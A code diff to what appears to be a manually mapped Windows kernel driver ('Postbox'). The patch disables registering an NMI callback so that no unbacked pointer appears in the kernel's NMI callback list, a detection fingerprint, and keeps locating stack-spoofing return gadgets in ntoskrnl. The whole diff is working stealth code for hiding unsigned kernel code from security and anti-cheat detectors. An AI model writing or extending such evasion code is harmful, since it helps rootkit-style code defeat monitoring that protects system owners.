@@ -1744,6 +1744,10 @@ static void PostboxNmiRefreshDetector(PostboxState* S)
 // kernel APCs disabled; there is no dedicated monitor thread.
 static void PostboxNmiMonitorStep(PostboxState* S)
 {
+#ifndef POSTBOX_NMI_ALLOW_MAPPED_CALLBACK
+    (void)S;
+    return;
+#else
     if (!S || !__atomic_load_n(&S->NmiSanitize.Active, __ATOMIC_ACQUIRE))
         return;
 
@@ -1771,6 +1775,7 @@ static void PostboxNmiMonitorStep(PostboxState* S)
             }
         }
     }
+#endif
 }
 
 #endif
@@ -1801,6 +1806,10 @@ static void PostboxNmiMonitorStep(PostboxState* S)
 // detector-gated so a system with no detector gets no KNMI node/ETW event.
 static bool PostboxNmiTryActivate(PostboxState* S)
 {
+#ifndef POSTBOX_NMI_ALLOW_MAPPED_CALLBACK
+    (void)S;
+    return false;
+#else
     if (!S) return false;
     auto& N = S->NmiSanitize;
     if (N.Active) return true;
@@ -1834,6 +1843,7 @@ static bool PostboxNmiTryActivate(PostboxState* S)
         N.Handle = 0;
     }
     return false;
+#endif
 }
 
 static bool PostboxNmiSanitizeInit(PostboxState* S, uint64_t ImageBase, uint64_t ImageSize)
@@ -1842,6 +1852,13 @@ static bool PostboxNmiSanitizeInit(PostboxState* S, uint64_t ImageBase, uint64_t
     auto& N = S->NmiSanitize;
     __builtin_memset(&N, 0, sizeof(N));
 
+#ifndef POSTBOX_NMI_ALLOW_MAPPED_CALLBACK
+    // Fail closed: the only available callback routine is mapped image code.
+    // Registering it would leave an unbacked pointer in KiNmiCallbackListHead,
+    // which is a direct DV-72 fingerprint. Leave Ready=0 so the PASSIVE worker
+    // never retries activation and no KNMI node is created.
+    return true;
+#else
     const address Nt = GetNtoskrnl();
     if (!Nt) return false;
 
@@ -1891,6 +1908,7 @@ static bool PostboxNmiSanitizeInit(PostboxState* S, uint64_t ImageBase, uint64_t
 
     PostboxNmiTryActivate(S);
     return true;
+#endif
 }
 
 static void PostboxNmiSanitizeStop(PostboxState* S)
@@ -4072,6 +4090,13 @@ bool PostboxStart(const PostboxConfig* Config)
         {
             PostboxNmiFindNt(PostboxStatePtr, Nt);
             g_PostboxShadowJumpGadget = PostboxNmiFindShadowJumpGadget(
+                Nt, PostboxStatePtr->NmiSanitize.NtSize);
+            // These are stack-spoof gadgets, not NMI-callback state. Publish
+            // them even when the NMI sanitizer fails closed, so the worker
+            // still takes the shadow epilogue (APC balance + reaper path).
+            PostboxStatePtr->NmiSanitize.PopRspRet = PostboxNmiFindPopRspRet(
+                Nt, PostboxStatePtr->NmiSanitize.NtSize);
+            PostboxStatePtr->NmiSanitize.PopRspRetSkip = PostboxNmiFindPopRspRetSkip(
                 Nt, PostboxStatePtr->NmiSanitize.NtSize);
         }
         if (uint64_t* ShadowArea = PostboxShadowArea())
